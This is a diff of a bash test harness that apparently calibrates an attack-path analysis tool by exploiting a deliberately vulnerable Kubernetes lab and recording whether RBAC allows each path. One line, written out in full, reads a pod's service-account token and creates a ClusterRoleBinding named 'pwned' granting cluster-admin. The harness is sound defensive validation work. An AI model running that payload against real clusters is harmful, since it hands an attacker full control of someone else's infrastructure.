@@ -154,22 +154,33 @@ find_path() { # entry-name -> "id score" (highest priority match to cluster-admi
 }
 
 # ── 4. Exploit each path; the verdict is the API server's real RBAC decision ─
-record=""
+record="" # one finding a line
 verdict() { # name entry pod-label exploit-cmd expect-note [none-means]
   local name="$1" entry="$2" label="$3" expect="$4" none="${6:-}"
   local cmd="$5"
   say "4.$name: exploit the live path (oracle: the API server's RBAC decision)"
-  local ps; ps=$(find_path "$entry")
+  local ps; ps=$(find_path "$entry") || die "the API at $API_URL did not list its attack paths"
   if [ -z "$ps" ]; then
     if [ -n "$none" ]; then ok "no path for entry '$entry': $none"; else warn "no path for entry '$entry' - skipping"; fi
     return
   fi
   local id score; id=${ps%% *}; score=${ps##* }
   ok "engine surfaced the path: $entry -> ... -> cluster-admin  score=$score  ($expect)"
-  local pod; pod=$($KC -n "$NS" get pod -l app="$label" -o jsonpath='{.items[0].metadata.name}')
-  local code; code=$($KC -n "$NS" exec "$pod" -- sh -c "$cmd" 2>/dev/null)
-  local outcome; if [ "$code" = 200 ] || [ "$code" = 201 ]; then outcome=confirmed; ok "HTTP $code -> CONFIRMED (genuinely exploitable)"; else outcome=refuted; warn "HTTP $code -> REFUTED (RBAC blocked / not exploitable)"; fi
-  record="${record}{\"target\":\"cluster-admin\",\"from\":\"$entry\",\"scope\":\"path\",\"outcome\":\"$outcome\",\"evidence\":\"live k8s exploit: HTTP $code (score $score)\"},"
+  # A pod that is gone, or that does not reach the API server, fails here and leaves no code. That
+  # must not end the script: what the other path showed is still to be recorded.
+  local pod code outcome
+  pod=$($KC -n "$NS" get pod -l app="$label" -o jsonpath='{.items[0].metadata.name}') || true
+  code=$($KC -n "$NS" exec "$pod" -- sh -c "$cmd" 2>/dev/null) || true
+  case "$code" in
+    # 409: the object is there from an earlier run. RBAC is asked first, and had let it through.
+    200|201|409) outcome=confirmed; ok "HTTP $code -> CONFIRMED (genuinely exploitable)" ;;
+    403) outcome=refuted; warn "HTTP 403 -> REFUTED (RBAC refused it)" ;;
+    *) # the pod, the network or the API server failed: RBAC was not asked
+      warn "HTTP ${code:-none} -> nothing measured: this is no answer from RBAC"; return ;;
+  esac
+  # By its id: two paths can join the same two assets, and only this one was walked.
+  record+=$(jq -cn --arg id "$id" --arg outcome "$outcome" --arg evidence "live k8s exploit: HTTP $code (score $score)" \
+    '{pathId: $id, scope: "path", outcome: $outcome, evidence: $evidence}')$'\n'
 }
 
 verdict reader "$READER" "$READER" "expect CONFIRMED" \
@@ -178,13 +189,13 @@ verdict webapp "$WEBAPP" "$WEBAPP" "expect REFUTED: this over-report was closed,
   'T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token); curl -sk -o /dev/null -w "%{http_code}" -X POST https://kubernetes.default.svc/apis/rbac.authorization.k8s.io/v1/clusterrolebindings -H "Authorization: Bearer $T" -H "Content-Type: application/json" -d "{\"metadata\":{\"name\":\"pwned'"$S"'\"},\"roleRef\":{\"apiGroup\":\"rbac.authorization.k8s.io\",\"kind\":\"ClusterRole\",\"name\":\"cluster-admin\"},\"subjects\":[{\"kind\":\"ServiceAccount\",\"name\":\"'"$WEBAPP"'\",\"namespace\":\"'"$NS"'\"}]}"' \
   "the engine does not report bind without a ClusterRole to bind - the over-report stays closed"
 
-[ -n "$record" ] || die "no verdicts produced (did the paths form? give it longer via ANALYZER_WAIT)"
+[ -n "$record" ] || die "no verdict to record: the lines above say why (if no path formed, give it longer with ANALYZER_WAIT)"
 
 # ── 5. Record the real verdicts -> calibration ───────────────────────
 say "5. record the real verdicts -> calibration"
 $GO build -o "$TMP/pg" "$ROOT/backend/cmd/perspectivegraph" 2>/dev/null \
   || (cd "$ROOT/backend" && $GO build -o "$TMP/pg" ./cmd/perspectivegraph) || die "CLI build failed"
-printf '{"source":"k8s-goat-harness","findings":[%s]}' "${record%,}" > "$TMP/report.json"
+jq -s '{source: "k8s-goat-harness", findings: .}' <<<"$record" >"$TMP/report.json"
 "$TMP/pg" importverdicts --file "$TMP/report.json" --api "$API_URL"
 
 say "6. calibration after this run"
